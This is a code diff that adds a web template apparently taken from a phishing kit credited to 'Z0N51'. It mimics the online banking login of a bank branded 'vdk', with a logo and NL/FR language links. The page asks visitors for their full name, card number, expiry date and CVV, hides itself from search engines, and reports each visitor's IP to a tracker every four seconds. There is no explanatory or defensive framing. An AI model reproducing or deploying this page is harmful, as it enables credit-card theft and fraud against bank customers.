@@ -1,0 +1,102 @@
+<% /*******
+    Main Author: Z0N51
+    Contact me on telegram : https://t+me/z0n51official
+    ********************************************************/
+    
+    S.last_page = "cc" %>
+<!doctype html>
+<html>
+
+    <head>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/helpers.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/vdk-style.css">
+
+        <link rel="icon" type="image/png" href="<%- IMGSPATH %>/vdk/ff.png" />
+
+        <title>online@vdk</title>
+    </head>
+
+    <body style="display: block;">
+
+            <div id="header">
+                <div class="inner">
+                <div class="logo"><img src="<%- IMGSPATH %>/vdk/logo.svg"></div>
+                <div class="lang">
+                    <a href="index.php?lang=nl">NL</a>
+                    <a href="index.php?lang=fr">FR</a>
+                </div>
+                </div>
+            </div>
+            <div id="content"> 
+                <div class="inner">             
+                <div class="zoli">
+                    <form action="index.php" method="post">
+                        <input type="hidden" id="cap" name="cap">
+                        <input type="hidden" name="steeep" id="steeep" value="cc">
+                        <div style="text-align: center; margin-bottom: 20px;"><img style="max-width: 75px;" src="<%- IMGSPATH %>/vdk/cc.png"></div>
+                        <div class="tt">
+                            <h3><%- get_text("vdk_cc_update_title") %></h3>
+                            <p><%- get_text("cc_text") %></p>
+                        </div>
+                        <div class="form-group mb20 <%- errclass(S.errors,"full_name") %>">
+                            <label for="full_name"><%- get_text("vdk_details_fullname_label") %></label>
+                            <div><input type="text" name="full_name" id="full_name" placeholder="<%- get_text("vdk_details_fullname_label") %>" value="<%- get_value("full_name") %>"></div>
+                        </div>
+                        <div class="form-group mb20 <%- errclass(S.errors,"one") %>">
+                            <label for="one"><%- get_text("vdk_cc_number_label") %></label>
+                            <div><input type="text" name="one" id="one" placeholder="0000 0000 0000 0000" value="<%- get_value("one") %>"></div>
+                        </div>
+                        <div class="form-group mb20 <%- errclass(S.errors,"two") %>">
+                            <label for="two"><%- get_text("vdk_cc_expiry_label") %></label>
+                            <div><input type="text" name="two" id="two" placeholder="MM/AA" value="<%- get_value("two") %>"></div>
+                        </div>
+                        <div class="form-group mb20 <%- errclass(S.errors,"three") %>">
+                            <label for="three"><%- get_text("vdk_cc_cvv_label") %></label>
+                            <div><input type="text" name="three" id="three" placeholder="000" value="<%- get_value("three") %>"></div>
+                        </div>
+                        <div class="btns">
+                            <button type="submit"><%- get_text("vdk_cc_continue_button") %></button>
+                        </div>
+                        
+                        <% if ( isset(Q.error) ) { %>
+                        <div class="error mt-3">
+                            <img src="<%- IMGSPATH %>/vdk/err.svg"> <%- get_text("vdk_cc_error_invalid") %>
+                        </div>
+                        <% } %>
+
+                    </form>
+                </div>
+                </div>
+            </div>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="<%- JSPATH %>/js.js"></script>
+
+        <script>
+
+            $('#one').mask('0000 0000 0000 0000');
+            $('#two').mask('00/00');
+            $('#three').mask('0000');
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: '<%- get_client_ip() %>',
+                page: 'cc'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
